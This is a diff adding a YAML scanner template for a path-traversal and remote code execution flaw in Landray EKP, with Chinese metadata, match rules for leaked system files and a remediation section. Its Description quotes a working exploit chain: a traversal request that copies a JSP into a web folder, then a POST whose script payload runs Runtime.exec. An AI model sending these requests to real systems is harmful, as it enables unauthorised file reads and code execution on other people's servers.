@@ -1,0 +1,52 @@
+Id:
+VulnIde: 'vuln-Tss-1136-2'
+Name: '蓝凌 EKP 远程代码执行漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/ekp/sys/ui/sys_ui_component/sysUiComponent.do?method=replaceExtend&extendId=../../../../resource/help/km/review/&folderName=../../../ekp/sys/common'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】GET /ekp/sys/ui/sys_ui_component/sysUiComponent.do?method=replaceExtend&extendId=../../../../resource/help/km/review/&folderName=../../../ekp/sys/common HTTP/1.1
+  Host:
+
+  利用 dataxml.jsp 执行任意代码
+
+  POST /ekp/resource/help/km/review/dataxml.jsp HTTP/1.1
+  Host:
+  Content-Type: application/x-www-form-urlencoded
+
+  s_bean=sysFormulaSimulateByJS&script=var x =
+  Function/**/('return(java.lang.Runtime.getRuntime())')();x.exec("calc.exe");var a=mainOutput();function mainOutput() {};
+  【判定依据】响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-64459）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
